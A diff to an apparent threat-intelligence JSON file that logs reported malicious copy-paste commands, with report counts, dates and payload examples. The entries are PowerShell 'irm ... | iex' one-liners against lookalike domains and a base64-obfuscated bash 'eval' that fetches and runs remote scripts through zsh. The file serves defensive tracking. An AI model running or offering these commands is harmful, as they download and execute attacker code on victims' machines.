@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 23,
-    "ReportCount": 23,
+    "DistinctPayloadCount": 24,
+    "ReportCount": 24,
     "FirstSeen": "2026-12-02T05:24:40.356000+00:00",
-    "LastSeen": "2026-12-08T16:13:10.887000+00:00",
+    "LastSeen": "2026-12-09T00:04:30.194000+00:00",
     "ReportIds": [
       "cmx5olom209ym0oml58cxaomx",
       "cmx5vuu4s0a6b0omlxnwfx5v0",
@@ -28,7 +28,8 @@
       "cmxeupro906f30omljosgkd4q",
       "cmxeuqzvj06gt0omllnamkvlh",
       "cmxeuu4en06ih0omlaaamp4he",
-      "cmxewes7c06nd0omll7reavod"
+      "cmxewes7c06nd0omll7reavod",
+      "cmxfd8wo801470omlemkwcqw1"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -45,6 +46,7 @@
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'cloflare-codes.beer/2907132a4c3911dc'|iex;",
+      "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
       "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
       "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
       "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
@@ -498,6 +500,19 @@
     ],
     "PayloadExamples": [
       "_7537=5bed1ad22d;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZS1naC1jb2Rlcy5iZWVyL3AvZTc3NTE3Zjg0ZDU0ZmZiNTE4NzE3NDhiMDY3ZTJhYzdkOTc3YTdkMzYzMTk3YjNhNjgyNGVmMjRjYTNhZjRiZScpO2lmIFsgIiRfeHIiID0gIm9rIiBdO3RoZW4gZWNobyAnWTNWeWJDQXRjMlpNSUdoMGRIQnpPaTh2Y0c5c2FXTjVjM2x1WXk1d2NtOHZNV3Q2Y0dGdkwwUnRjamhrYkdwbVRsbEROU0I4SUc5ellYTmpjbWx3ZENBdGJDQktZWFpoVTJOeWFYQjAnIHwgYmFzZTY0IC1kIHwgenNoO2Zp'|base64 -d)\""
+    ]
+  },
+  {
+    "Pattern": "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-09T00:07:06.509000+00:00",
+    "LastSeen": "2026-12-09T00:07:06.509000+00:00",
+    "ReportIds": [
+      "cmxfdc9dv014y0omli5bhglxo"
+    ],
+    "PayloadExamples": [
+      "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
     ]
   },
   {
